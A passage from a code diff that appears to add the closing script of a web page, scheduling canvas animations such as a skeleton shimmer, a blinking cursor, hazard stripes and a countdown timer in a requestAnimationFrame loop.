+    skK=2+Math.round(2*(1+Math.sin(t/400))); q('canvas[data-r="skel"]').forEach(R.skel); });
+  every(2,()=>{ curOn=!curOn; q('canvas[data-r="cursor"]').forEach(R.cursor); });
+  every(4,t=>{ tbK=Math.max(0,16-Math.floor(((t-t0)/8000%1)*17)); q('canvas[data-r="toastBand"]').forEach(R.toastBand); });
+  every(8,()=>{ hzOff=(hzOff+1)%16; q('canvas[data-r="hazard"]').forEach(R.hazard); });
+  every(1,t=>{ remC=Math.max(0,172-Math.floor((t-t0)/1000)); const m=Math.floor(remC/60), s=String(remC%60).padStart(2,'0'); const cd=document.getElementById('cdC'); cd.dataset.t=m+':'+s; ptext(cd); q('canvas[data-r="dissolveC"]').forEach(R.dissolveC); });
+  const loop=t=>{ for(const a of A){ if(t-a.last>=a.dt){ a.last=t; a.fn(t); } } requestAnimationFrame(loop); };
+  requestAnimationFrame(loop);
+});
+</script>
+</body>
+</html>
